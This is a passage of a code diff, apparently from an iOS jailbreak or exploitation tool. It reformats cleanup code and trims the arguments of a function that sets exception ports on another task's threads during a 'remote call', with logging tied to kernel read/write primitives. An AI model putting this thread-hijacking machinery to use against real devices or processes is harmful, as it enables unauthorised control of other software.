+                wakePhase = atomic_load_explicit(&wakeContext->phase, memory_order_acquire);
                 if (wakePhase == RCDuoMutexWakeCancelled) break;
                 usleep(10000);
             }
         }
-        wakePhase = atomic_load_explicit(&wakeContext->phase,
-                                         memory_order_acquire);
-        if (wakePthread &&
-            (wakePhase == RCDuoMutexWakeDone ||
-             wakePhase == RCDuoMutexWakeCancelled)) {
+        wakePhase = atomic_load_explicit(&wakeContext->phase, memory_order_acquire);
+        if (wakePthread && (wakePhase == RCDuoMutexWakeDone || wakePhase == RCDuoMutexWakeCancelled)) {
             pthread_join(wakePthread, NULL);
             wakeThreadReleased = YES;
         }
         if (wakeThreadReleased) {
-            if (MACH_PORT_VALID(wakeMach))
-                mach_port_deallocate(mach_task_self(), wakeMach);
+            if (MACH_PORT_VALID(wakeMach)) mach_port_deallocate(mach_task_self(), wakeMach);
             free(wakeContext);
         } else if (wakePthread) {
             RCLog(logger,
-                @"RC DUO CLEANUP wake_owner_quarantined=1 phase=%d reboot_required=1",
-                wakePhase);
+                  @"RC DUO CLEANUP wake_owner_quarantined=1 phase=%d reboot_required=1",
+                  wakePhase);
         } else {
             free(wakeContext);
         }
@@ -2166,9 +1815,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
         .restoreValue = { originalMachInfo, originalCode },
     };
     if (!RCSetExceptionPortWithTRODance(
-            selfTask, targetTask, targetThread,
-            targetTro,
-            targetCtid,
+            selfTask, targetTro,
             dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort,
             EXCEPTION_STATE | MACH_EXCEPTION_CODES,
             ARM_THREAD_STATE64, &postWake,
@@ -2409,8 +2056,8 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger,
             BOOL clearMayHaveChangedActions = NO;
             BOOL clearDummyMutexSafe = YES;
             if (!RCSetExceptionPortWithTRODance(
-                    selfTask, targetTask, targetThread, liveTargetTro,
-                    targetCtid, dummyThreadMach, dummyThread, liveDummyTro,
+                    selfTask, liveTargetTro,
+                    dummyThreadMach, dummyThread, liveDummyTro,
                     masks, MACH_PORT_NULL,
                     EXCEPTION_STATE | MACH_EXCEPTION_CODES,
                     ARM_THREAD_STATE64, NULL,
